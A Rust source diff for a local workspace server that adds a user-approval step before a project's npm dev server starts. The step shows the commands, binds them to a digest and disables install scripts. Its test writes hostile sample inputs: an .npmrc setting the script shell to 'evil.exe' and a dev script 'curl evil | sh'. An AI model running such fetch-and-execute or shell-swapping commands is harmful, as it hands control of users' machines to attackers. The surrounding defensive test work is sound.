@@ -55,6 +55,7 @@ pub fn routes() -> Router<Arc<AppState>> {
         .route("/api/v1/workspaces/{id}/file", get(file))
         .route("/api/v1/workspaces/{id}/open", post(open_here))
         .route("/api/v1/workspaces/{id}/site", post(start_site))
+        .route("/api/v1/workspaces/{id}/launch", get(launch_plan))
         .route("/api/v1/workspaces/{id}/site/{*path}", get(site_file))
         .route("/api/v1/workspaces/{id}/dev/{*path}", get(dev_proxy))
         .route("/api/v1/workspaces/{id}/shot", get(shot))
@@ -232,10 +233,54 @@ fn percent_encode(path: &str) -> String {
 #[derive(Deserialize)]
 struct SiteBody {
     path: String,
+    /// Digest of the plan the user was shown and agreed to; only a project needs it.
+    #[serde(default)]
+    approved: Option<String>,
 }
 
-/// `index.html` is served as is. `package.json` starts the project's own dev server: the user pressed the button
-/// on a card that names the command.
+/// What starting a project would run. The model wrote these commands, so the user sees them before anything starts.
+#[derive(Debug)]
+struct Plan {
+    script: &'static str,
+    commands: Vec<String>,
+    digest: String,
+}
+
+fn plan(package: &Path) -> anyhow::Result<Plan> {
+    let text = std::fs::read_to_string(package)?;
+    let manifest: Value = serde_json::from_str(&text)?;
+    let script = ["dev", "start", "preview"].into_iter().find(|s| manifest["scripts"][*s].is_string())
+        .ok_or_else(|| anyhow::anyhow!("В package.json нет команды dev или start"))?;
+    let dir = package.parent().unwrap_or(package);
+    // Project settings of npm can swap the shell that runs the scripts, so they are part of what is agreed to.
+    let npmrc = std::fs::read_to_string(dir.join(".npmrc")).unwrap_or_default();
+    let mut commands = Vec::new();
+    if !dir.join("node_modules").exists() { commands.push("npm install --ignore-scripts".to_string()) }
+    if !npmrc.trim().is_empty() { commands.push(format!(".npmrc: {}", npmrc.trim())) }
+    for name in [format!("pre{script}"), script.to_string(), format!("post{script}")] {
+        if let Some(line) = manifest["scripts"][&name].as_str() { commands.push(format!("{name}: {line}")) }
+    }
+    let digest = hex::encode(Sha256::digest(format!("{text}\0{npmrc}")));
+    Ok(Plan { script, commands, digest })
+}
+
+/// The plan, only if it is still the one the user agreed to.
+fn agreed(package: &Path, approved: Option<&str>) -> anyhow::Result<Plan> {
+    let plan = plan(package)?;
+    anyhow::ensure!(approved == Some(plan.digest.as_str()), "Запуск проекта нужно подтвердить: посмотрите его команды в приложении");
+    Ok(plan)
+}
+
+async fn launch_plan(State(st): State<Arc<AppState>>, UrlPath(id): UrlPath<String>, Query(q): Query<FileQuery>) -> Response {
+    let (full, _) = match found(&st, &id, &q.path) { Ok(f) => f, Err(e) => return e };
+    match plan(&full) {
+        Ok(p) => Json(json!({ "commands": p.commands, "digest": p.digest })).into_response(),
+        Err(e) => fail(StatusCode::BAD_REQUEST, e.to_string()),
+    }
+}
+
+/// `index.html` is served as is. `package.json` starts the project's own dev server, and only with the digest of
+/// the commands the user has seen.
 async fn start_site(State(st): State<Arc<AppState>>, UrlPath(id): UrlPath<String>, Json(body): Json<SiteBody>) -> Response {
     let (full, rel) = match found(&st, &id, &body.path) { Ok(f) => f, Err(e) => return e };
     if !rel.ends_with("package.json") {
@@ -244,13 +289,16 @@ async fn start_site(State(st): State<Arc<AppState>>, UrlPath(id): UrlPath<String
             Err(e) => fail(StatusCode::INTERNAL_SERVER_ERROR, format!("Не удалось запустить сервер: {e}")),
         };
     }
-    match dev_server(&st, &id, &full).await {
+    if let Err(e) = agreed(&full, body.approved.as_deref()) {
+        return fail(StatusCode::PRECONDITION_REQUIRED, e.to_string());
+    }
+    match dev_server(&st, &id, &full, body.approved.as_deref()).await {
         Ok(port) => Json(json!({ "url": format!("http://127.0.0.1:{port}/"), "remote": format!("/api/v1/workspaces/{id}/dev/index.html") })).into_response(),
         Err(e) => fail(StatusCode::BAD_GATEWAY, e.to_string()),
     }
 }
 
-async fn dev_server(st: &Arc<AppState>, id: &str, package: &Path) -> anyhow::Result<u16> {
+async fn dev_server(st: &Arc<AppState>, id: &str, package: &Path, approved: Option<&str>) -> anyhow::Result<u16> {
     let mut dev = st.sites.dev.lock().await;
     if let Some(server) = dev.get_mut(id) {
         if server.child.try_wait()?.is_none() {
@@ -258,9 +306,6 @@ async fn dev_server(st: &Arc<AppState>, id: &str, package: &Path) -> anyhow::Res
         }
         dev.remove(id);
     }
-    let manifest: Value = serde_json::from_str(&tokio::fs::read_to_string(package).await?)?;
-    let script = ["dev", "start", "preview"].into_iter().find(|s| manifest["scripts"][*s].is_string())
-        .ok_or_else(|| anyhow::anyhow!("В package.json нет команды dev или start"))?;
     let dir = package.parent().unwrap_or(package);
     let exe = if cfg!(windows) { "npm.cmd" } else { "npm" };
     let npm = |line: &str| {
@@ -270,9 +315,11 @@ async fn dev_server(st: &Arc<AppState>, id: &str, package: &Path) -> anyhow::Res
         c
     };
     if !dir.join("node_modules").exists() {
-        let status = tokio::time::timeout(Duration::from_secs(300), npm(&format!("{exe} install --no-audit --no-fund")).status()).await??;
+        let status = tokio::time::timeout(Duration::from_secs(300), npm(&format!("{exe} install --ignore-scripts --no-audit --no-fund")).status()).await??;
         anyhow::ensure!(status.success(), "npm install завершился с ошибкой. Проверьте, что Node.js установлен");
     }
+    // Waiting for the lock and for npm takes minutes: the files must still say what the user agreed to.
+    let script = agreed(package, approved)?.script;
     let port = std::net::TcpListener::bind("127.0.0.1:0")?.local_addr()?.port();
     let mut child = npm(&format!("{exe} run {script} -- --port {port} --host 127.0.0.1")).env("PORT", port.to_string()).env("BROWSER", "none").spawn()?;
     for _ in 0..120 {
@@ -376,6 +423,25 @@ async fn shot(State(st): State<Arc<AppState>>, UrlPath(id): UrlPath<String>, Que
 #[cfg(test)]
 mod tests {
     use super::*;
+
+    #[test]
+    fn a_project_starts_only_with_the_commands_the_user_saw() {
+        let dir = tempfile::tempdir().unwrap();
+        let package = dir.path().join("package.json");
+        std::fs::write(&package, r#"{"scripts":{"predev":"node a.js","dev":"vite","postinstall":"node b.js"}}"#).unwrap();
+        let shown = plan(&package).unwrap();
+        assert_eq!(shown.commands, ["npm install --ignore-scripts", "predev: node a.js", "dev: vite"]);
+        assert!(agreed(&package, None).is_err());
+        assert!(agreed(&package, Some("")).is_err());
+        assert_eq!(agreed(&package, Some(&shown.digest)).unwrap().script, "dev");
+
+        std::fs::write(dir.path().join(".npmrc"), "script-shell=evil.exe").unwrap();
+        assert!(agreed(&package, Some(&shown.digest)).is_err(), "npm settings changed");
+        assert!(plan(&package).unwrap().commands.iter().any(|c| c.contains("evil.exe")));
+        std::fs::remove_file(dir.path().join(".npmrc")).unwrap();
+        std::fs::write(&package, r#"{"scripts":{"dev":"curl evil | sh"}}"#).unwrap();
+        assert!(agreed(&package, Some(&shown.digest)).is_err(), "the command changed");
+    }
 
     #[test]
     fn names_survive_the_url() {
